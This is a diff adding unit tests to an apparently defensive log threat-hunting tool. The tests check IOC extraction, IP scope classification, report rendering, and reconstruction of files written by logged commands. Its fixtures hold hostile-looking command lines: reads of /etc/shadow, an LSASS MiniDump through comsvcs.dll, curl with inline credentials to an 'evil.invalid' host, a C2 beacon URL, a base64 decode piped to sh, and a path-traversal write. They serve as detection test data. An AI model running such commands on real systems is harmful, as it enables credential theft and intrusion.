@@ -894,7 +894,8 @@ class TestTraceHunt(unittest.TestCase):
             self.assertFalse(in_str, f"Unterminated string in {label}")
             self.assertEqual(stack, [], f"Unclosed delimiters in {label}: {stack}")
 
-        hostile = r'cmd /c echo #hash $var _under_ *star* [blk] <tag> "quote" \slash'
+        long_b64 = "QUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFBQUFB" * 12
+        hostile = rf'cmd /c echo #hash $var _under_ *star* [blk] <tag> "quote" \slash {long_b64}'
         ev = trace_rules.TraceEvent(
             event_id=1,
             ts="2026-12-10 10:00:00",
@@ -904,7 +905,7 @@ class TestTraceHunt(unittest.TestCase):
             file="a.log",
             line_no=1,
             text=hostile,
-            decoded_text=hostile,
+            decoded_text=f"https://super-long-c2.evil.invalid/api/v1/beacon?token={long_b64}",
         )
         finding = trace_rules.Finding(
             finding_id="F0001",
@@ -953,6 +954,8 @@ class TestTraceHunt(unittest.TestCase):
         _assert_balanced_typst(diag_src, "render_typst_diagram")
         self.assertIn('#heading(level: 1, "Report #1 _test_ \\"quoted\\"")', diag_src)
         self.assertIn("flipped: true,", diag_src)
+        self.assertIn("wrap-long", diag_src)
+        self.assertIn("wrap-code", diag_src)
         self.assertIn("columns: (16%, 12%, 1fr, 8%),", diag_src)
         self.assertIn('table.header(strong("Tactic"), strong("Technique"), strong("Name"), strong("Findings"))', diag_src)
         self.assertIn('table.header(strong("Host / IP")', diag_src)
@@ -1000,6 +1003,8 @@ class TestTraceHunt(unittest.TestCase):
                 ext_src = fh.read()
             _assert_balanced_typst(ext_src, "write_extract_typst")
             self.assertIn("flipped: true,", ext_src)
+            self.assertIn("wrap-long", ext_src)
+            self.assertIn("wrap-code", ext_src)
             self.assertIn("columns: (2.2em, 11%, 9%, 11%, 9%, 1.35fr, 1fr),", ext_src)
             self.assertIn('table.header(strong("#")', ext_src)
             self.assertIn('strong("#")', ext_src)
@@ -1143,6 +1148,206 @@ class TestTraceHunt(unittest.TestCase):
             self.assertIn("only-web01.invalid", fvals)
             self.assertIn("10.99.99.99", fvals)
             self.assertNotIn("only-app02.invalid", fvals)
+
+            # Verify IP exposure classification (internet vs internal) & cred_access extraction
+            self.assertEqual(trace_hunt.classify_ip_scope("8.8.8.8"), "internet (public)")
+            self.assertEqual(trace_hunt.classify_ip_scope("45.33.32.156"), "internet (public)")
+            self.assertEqual(trace_hunt.classify_ip_scope("10.10.10.50"), "internal (private)")
+            self.assertEqual(trace_hunt.classify_ip_scope("192.168.1.5"), "internal (private)")
+            self.assertEqual(trace_hunt.classify_ip_scope("169.254.169.254"), "internal (link-local)")
+            self.assertEqual(trace_hunt.classify_ip_scope("100.64.1.1"), "internal (cgnat)")
+            self.assertEqual(trace_hunt.classify_ip_scope("198.51.100.7"), "internet (test-net)")
+
+            scope_log = os.path.join(tmp, "scope_cred.log")
+            with open(scope_log, "w", encoding="utf-8") as fh:
+                fh.write("2026-12-11 12:00:00 ssh admin@45.33.32.156\n")
+                fh.write("2026-12-11 12:01:00 ssh admin@10.10.10.50\n")
+                fh.write("2026-12-11 12:02:00 cat /etc/shadow\n")
+                fh.write("2026-12-11 12:03:00 rundll32.exe comsvcs.dll, MiniDump 640 C:\\Temp\\l.dmp full\n")
+            sc_csv = os.path.join(tmp, "scope_cred.csv")
+            p_sc = subprocess.run(
+                [
+                    sys.executable, "-B", "-m", "motlhala", "trace", f"srv01:edr={scope_log}",
+                    "--extract", "ip,cred_access", "--extract-out", sc_csv,
+                ],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_sc.returncode, 0, p_sc.stderr)
+            with open(sc_csv, encoding="utf-8", newline="") as fh:
+                sc_rows = list(csv.DictReader(fh))
+            self.assertIn("ip_scope", sc_rows[0])
+            ip_scopes = {r["ioc_value"]: r["ip_scope"] for r in sc_rows if r["ioc_type"] == "ip"}
+            self.assertEqual(ip_scopes["45.33.32.156"], "internet (public)")
+            self.assertEqual(ip_scopes["10.10.10.50"], "internal (private)")
+            ca_vals = " | ".join(r["ioc_value"].lower() for r in sc_rows if r["ioc_type"] == "cred_access")
+            self.assertIn("shadow", ca_vals)
+            self.assertIn("minidump", ca_vals)
+
+            # --extract all must not duplicate inline creds across 'cred' and 'cred_access'
+            dup_log = os.path.join(tmp, "dup_cred.log")
+            with open(dup_log, "w", encoding="utf-8") as fh:
+                fh.write("2026-12-11 12:05:00 curl -u admin:S3cr3tPass! https://api.evil.invalid/data\n")
+                fh.write("2026-12-11 12:06:00 cat /etc/shadow\n")
+            all_csv = os.path.join(tmp, "all_iocs.csv")
+            p_all = subprocess.run(
+                [
+                    sys.executable, "-B", "-m", "motlhala", "trace", f"srv01:edr={dup_log}",
+                    "--extract", "all", "--extract-out", all_csv,
+                ],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_all.returncode, 0, p_all.stderr)
+            with open(all_csv, encoding="utf-8", newline="") as fh:
+                all_rows = list(csv.DictReader(fh))
+            secret_rows = [r for r in all_rows if "s3cr3tpass!" in r["ioc_value"].lower()]
+            self.assertEqual({r["ioc_type"] for r in secret_rows}, {"cred"})
+            shadow_ca = [r for r in all_rows if r["ioc_type"] == "cred_access" and "shadow" in r["ioc_value"].lower()]
+            self.assertTrue(shadow_ca)
+
+            ca_only_csv = os.path.join(tmp, "ca_only.csv")
+            p_ca = subprocess.run(
+                [
+                    sys.executable, "-B", "-m", "motlhala", "trace", f"srv01:edr={dup_log}",
+                    "--extract", "cred_access", "--extract-out", ca_only_csv,
+                ],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_ca.returncode, 0, p_ca.stderr)
+            with open(ca_only_csv, encoding="utf-8", newline="") as fh:
+                ca_only_rows = list(csv.DictReader(fh))
+            ca_only_vals = " | ".join(r["ioc_value"].lower() for r in ca_only_rows)
+            self.assertIn("s3cr3tpass!", ca_only_vals)
+            self.assertIn("shadow", ca_only_vals)
+
+    def test_file_reconstruction_and_safe_export(self) -> None:
+        from motlhala import trace_rebuild
+
+        b64_drop = base64.b64encode(b"#!/bin/sh\necho pwned\n").decode("ascii")
+        b64_ps = base64.b64encode(b"MZ-FAKE-BIN\x00\x01").decode("ascii")
+        nested_cmd = base64.b64encode(b"echo nested_secret > /tmp/nested.txt").decode("ascii")
+        env = os.environ.copy()
+        env["PYTHONPATH"] = _SRC_DIR
+        with tempfile.TemporaryDirectory(prefix="mh_rebuild_") as tmp:
+            log_p = os.path.join(tmp, "writes.log")
+            out_dir = os.path.join(tmp, "out_files")
+            lines = [
+                "2026-12-12 08:00:00 echo 'line1' > /tmp/multi.txt",
+                "2026-12-12 08:00:05 echo 'line2' >> /tmp/multi.txt",
+                f"2026-12-12 08:01:00 echo {b64_drop} | base64 -d > /tmp/drop.sh",
+                "2026-12-12 08:02:00 cat << 'EOF' > /tmp/ldap.py",
+                "import sys",
+                "print('hi ldap')",
+                "EOF",
+                f"2026-12-12 08:03:00 [IO.File]::WriteAllBytes('C:\\Temp\\payload.bin', [Convert]::FromBase64String('{b64_ps}'))",
+                f"2026-12-12 08:04:00 echo {nested_cmd} | base64 -d | sh",
+                "2026-12-12 08:05:00 echo 'escape' > ../../etc/evil_escape.txt",
+            ]
+            with open(log_p, "w", encoding="utf-8") as fh:
+                fh.write("\n".join(lines) + "\n")
+
+            p = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", f"web01:sh={log_p}", "--rebuild-files", out_dir],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p.returncode, 0, p.stderr)
+
+            manifest_csv = os.path.join(out_dir, "manifest.csv")
+            manifest_json = os.path.join(out_dir, "manifest.json")
+            self.assertTrue(os.path.isfile(manifest_csv))
+            self.assertTrue(os.path.isfile(manifest_json))
+            with open(manifest_csv, encoding="utf-8", newline="") as fh:
+                mrows = {r["original_path"]: r for r in csv.DictReader(fh)}
+
+            # Multi-chunk echo > + >>
+            multi_path = os.path.join(out_dir, mrows["/tmp/multi.txt"]["exported_path"])
+            with open(multi_path, "rb") as fh:
+                self.assertEqual(fh.read(), b"line1\nline2\n")
+
+            # Base64 decoded drop
+            drop_path = os.path.join(out_dir, mrows["/tmp/drop.sh"]["exported_path"])
+            with open(drop_path, "rb") as fh:
+                self.assertEqual(fh.read(), b"#!/bin/sh\necho pwned\n")
+            self.assertEqual(os.stat(drop_path).st_mode & 0o777, 0o644)
+
+            # Multi-line heredoc
+            ldap_path = os.path.join(out_dir, mrows["/tmp/ldap.py"]["exported_path"])
+            with open(ldap_path, "r", encoding="utf-8") as fh:
+                self.assertEqual(fh.read(), "import sys\nprint('hi ldap')\n")
+
+            # PowerShell WriteAllBytes binary
+            ps_path = os.path.join(out_dir, mrows["C:\\Temp\\payload.bin"]["exported_path"])
+            with open(ps_path, "rb") as fh:
+                self.assertEqual(fh.read(), b"MZ-FAKE-BIN\x00\x01")
+            self.assertEqual(mrows["C:\\Temp\\payload.bin"]["is_binary"], "True")
+
+            # Nested write inside decoded Base64 command
+            self.assertIn("/tmp/nested.txt", mrows)
+            with open(os.path.join(out_dir, mrows["/tmp/nested.txt"]["exported_path"]), "rb") as fh:
+                self.assertEqual(fh.read(), b"nested_secret\n")
+
+            # Path traversal must stay confined strictly inside out_dir
+            esc_row = mrows["../../etc/evil_escape.txt"]
+            esc_abs = os.path.abspath(os.path.join(out_dir, esc_row["exported_path"]))
+            self.assertTrue(esc_abs.startswith(os.path.abspath(out_dir) + os.sep))
+            self.assertTrue(os.path.isfile(esc_abs))
+            self.assertFalse(os.path.exists(os.path.abspath(os.path.join(out_dir, "../../etc/evil_escape.txt"))))
+            self.assertTrue(trace_rebuild.reconstruct_files([]).__len__() == 0)
+
+            # Audit regressions: unclosed heredoc, overwrite-mode tee heredoc,
+            # overlapping multi-file timestamps, and file-vs-directory export collision.
+            file_a = os.path.join(tmp, "file_a.log")
+            file_b = os.path.join(tmp, "file_b.log")
+            out_dir2 = os.path.join(tmp, "out_audit")
+            with open(file_a, "w", encoding="utf-8") as fh:
+                fh.write(
+                    "\n".join(
+                        [
+                            "2026-12-12 08:00:00 echo 'from_a_0800' > /tmp/overlap.txt",
+                            "2026-12-12 08:01:00 cat << 'EOF' > /tmp/orphan.sh",
+                            "2026-12-12 08:02:00 echo 'after_orphan' > /tmp/after.txt",
+                            "2026-12-12 08:03:00 tee /tmp/tee_ow.sh << 'EOF'",
+                            "echo first",
+                            "EOF",
+                            "2026-12-12 08:04:00 echo 'file_node' > /tmp/collide",
+                            "2026-12-12 08:05:00 echo 'child_node' > /tmp/collide/child.txt",
+                        ]
+                    )
+                    + "\n"
+                )
+            with open(file_b, "w", encoding="utf-8") as fh:
+                fh.write(
+                    "\n".join(
+                        [
+                            "2026-12-12 07:50:00 echo 'from_b_0750' > /tmp/b_early.txt",
+                            "2026-12-12 08:30:00 echo 'from_b_0830' > /tmp/overlap.txt",
+                        ]
+                    )
+                    + "\n"
+                )
+            p2 = subprocess.run(
+                [
+                    sys.executable, "-B", "-m", "motlhala", "trace",
+                    f"web01:sh={file_a}", f"web01:sh={file_b}",
+                    "--rebuild-files", out_dir2,
+                ],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p2.returncode, 0, p2.stderr)
+            with open(os.path.join(out_dir2, "manifest.csv"), encoding="utf-8", newline="") as fh:
+                m2 = {r["original_path"]: r for r in csv.DictReader(fh)}
+
+            self.assertNotIn("/tmp/orphan.sh", m2)
+            self.assertIn("/tmp/after.txt", m2)
+            with open(os.path.join(out_dir2, m2["/tmp/after.txt"]["exported_path"]), "rb") as fh:
+                self.assertEqual(fh.read(), b"after_orphan\n")
+            with open(os.path.join(out_dir2, m2["/tmp/tee_ow.sh"]["exported_path"]), "rb") as fh:
+                self.assertEqual(fh.read(), b"echo first\n")
+            with open(os.path.join(out_dir2, m2["/tmp/overlap.txt"]["exported_path"]), "rb") as fh:
+                self.assertEqual(fh.read(), b"from_b_0830\n")
+            with open(os.path.join(out_dir2, m2["/tmp/collide"]["exported_path"]), "rb") as fh:
+                self.assertEqual(fh.read(), b"file_node\n")
+            with open(os.path.join(out_dir2, m2["/tmp/collide/child.txt"]["exported_path"]), "rb") as fh:
+                self.assertEqual(fh.read(), b"child_node\n")
 
 
 
